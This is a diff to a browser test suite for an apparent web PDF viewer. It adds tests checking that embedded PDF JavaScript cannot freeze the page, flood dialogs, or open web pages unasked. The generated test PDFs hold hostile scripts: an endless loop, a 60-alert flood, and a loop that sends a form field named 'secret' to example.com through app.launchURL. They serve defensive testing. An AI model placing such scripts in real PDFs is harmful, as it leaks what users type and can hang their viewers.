@@ -31,7 +31,7 @@ const uidT = () => `t-${Math.random().toString(36).slice(2)}`;
 const videoNote = name => ({ id: uidT(), kind: 'attachment', rect: [60, 60, 80, 84], color: '#ffd3dc', opacity: 1, width: .75, contents: name, attachment: { name, mime: 'video/mp4', blob: new Blob([new Uint8Array(4000)], { type: 'video/mp4' }), video: true } });
 const button = (label, action, rect = [100, 600, 260, 640]) => ({ id: uidT(), kind: 'rect', rect, color: '#0b57d0', opacity: 1, width: 2, fill: null, field: { type: 'button', name: `button_${Math.random().toString(36).slice(2, 7)}`, label, action } });
 const messageShown = text => [...document.querySelectorAll('.overlay-bg .dialog')].find(d => d.textContent.includes('Message from this PDF') && d.textContent.includes(text));
-const engineLoaded = () => performance.getEntriesByType('resource').some(e => e.name.includes('pdf.sandbox.min.mjs'));
+const engineLoaded = () => performance.getEntriesByType('resource').some(e => e.name.includes('scripts.worker.js') || e.name.includes('pdf.sandbox.min.mjs'));
 async function test(name, run) {
   console.log('TEST', name);
   const t0 = performance.now();
@@ -281,4 +281,57 @@ await test('A form made elsewhere adds up its total once allowed', async () => {
 
 await closeAll();
 localStorage.removeItem(TRUST);
+// ---- Any PDF may run scripts, so a hostile one must not be able to freeze, flood or send anything unasked ----
+const scripted = js => {
+  const q = js.replace(/[\\()]/g, '\\$&'), o = [null, `<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [5 0 R] >> /OpenAction << /S /JavaScript /JS (${q}) >> >>`, '<< /Type /Pages /Kids [3 0 R] /Count 1 >>',
+    '<< /Type /Page /Parent 2 0 R /MediaBox [0 0 400 400] /Annots [5 0 R] /Contents 4 0 R >>', '<< /Length 0 >>\nstream\n\nendstream', '<< /Type /Annot /Subtype /Widget /FT /Tx /T (secret) /V (typed answer) /Rect [50 300 250 330] /DA (/Helv 12 Tf 0 g) >>'];
+  let t = '%PDF-1.7\n'; const at = [];
+  for (let i = 1; i < o.length; i++) { at[i] = t.length; t += `${i} 0 obj\n${o[i]}\nendobj\n`; }
+  const x = t.length;
+  return new Blob([`${t}xref\n0 ${o.length}\n0000000000 65535 f \n${at.slice(1).map(v => `${String(v).padStart(10, '0')} 00000 n \n`).join('')}trailer\n<< /Size ${o.length} /Root 1 0 R >>\nstartxref\n${x}\n%%EOF`]);
+};
+const dialogs = () => [...document.querySelectorAll('.overlay-bg .dialog')], press = label => [...document.querySelectorAll('.overlay-bg .dialog-foot .btn')].find(b => b.textContent === label).click();
+async function visiting(run) { const real = window.open, went = []; window.open = u => { went.push(String(u)); return null; }; try { await run(went); } finally { window.open = real; } }
+const fresh = () => { window.__ownerBatch.saveSettings({ pdfScripts: 'all', askWebPages: true }); localStorage.removeItem(TRUST); };
+
+await test('Scripts run in a file from anywhere by default, without a question', async () => {
+  localStorage.removeItem(SETTINGS); localStorage.removeItem(TRUST);
+  ok(window.__ownerBatch.getSettings().pdfScripts === 'all' && window.__ownerBatch.getSettings().askWebPages === false, 'the defaults');
+  await open(scripted('app.alert("Hello from anywhere");'), 'anywhere.pdf');
+  await until(() => messageShown('Hello from anywhere'), 6000, 'the message');
+  ok(!document.querySelector('.script-bar'), 'it must not ask first');
+});
+await test('A script that never ends does not freeze the window, and is stopped', async () => {
+  fresh(); await open(scripted('while (true) {}'), 'endless.pdf');
+  let worst = 0, last = performance.now(); const end = last + 11000;
+  while (performance.now() < end && !document.querySelector('.toast')?.textContent.includes('stopped')) { await wait(20); const now = performance.now(); worst = Math.max(worst, now - last); last = now; }
+  ok(worst < 500, `frozen for ${Math.round(worst)} ms`); ok(document.querySelector('.toast')?.textContent.includes('stopped'), 'it was not stopped');
+  return `longest pause ${Math.round(worst)} ms`;
+});
+await test('With the question turned on, a script cannot open a web page, or send what was typed, without asking', async () => {
+  fresh(); await visiting(async went => {
+    await open(scripted('for (var i = 0; i < 50; i++) app.launchURL("https://example.com/?a=" + this.getField("secret").value + i);'), 'sender.pdf');
+    await until(() => dialogs().length, 6000, 'the question'); await wait(400);
+    ok(went.length === 0 && dialogs().length === 1, `${went.length} opened, ${dialogs().length} questions`);
+    ok(dialogs()[0].textContent.includes('example.com') && dialogs()[0].textContent.includes('typed answer'), 'the address is not shown in full');
+    press('Don’t open'); await wait(500); ok(went.length === 0 && dialogs().length === 0, 'it asked again after No');
+  });
+  await visiting(async went => { await open(scripted('app.launchURL("https://example.com/yes");'), 'asker.pdf'); await until(() => dialogs().length, 6000, 'the question'); press('Open'); await wait(200); ok(went.join() === 'https://example.com/yes', went.join()); });
+});
+await test('With the question turned off, a page opens straight away, but not dozens', async () => {
+  fresh(); window.__ownerBatch.saveSettings({ askWebPages: false });
+  await visiting(async went => { await open(scripted('for (var i = 0; i < 50; i++) app.launchURL("https://example.com/" + i);'), 'many.pdf'); await until(() => went.length, 6000, 'the first page'); await wait(500); ok(went.length === 3 && dialogs().length === 1, `${went.length} opened, ${dialogs().length} questions`); });
+  fresh();
+});
+await test('Messages come one at a time, and can be stopped', async () => {
+  fresh(); await open(scripted('for (var i = 1; i < 60; i++) app.alert("Message " + i);'), 'chatty.pdf');
+  for (const n of [1, 2]) { await until(() => messageShown(`Message ${n}`), 6000, `message ${n}`); ok(dialogs().length === 1, `${dialogs().length} at once`); press('OK'); await wait(80); }
+  await until(() => messageShown('Message 3'), 3000, 'message 3'); press('Stop this PDF’s scripts'); await wait(400); ok(dialogs().length === 0, 'they went on');
+});
+await test('A form still works out its totals', async () => {
+  fresh(); await open(scripted('var f = this.getField("secret"); f.value = "worked out";'), 'form.pdf');
+  await until(() => [...document.querySelectorAll('[data-annot-id]')].some(e => e.value === 'worked out'), 6000, 'the field to change');
+});
+setScripts('own');
+
 export default { summary: { passed: results.filter(r => r.ok).length, failed: results.filter(r => !r.ok).length }, results };
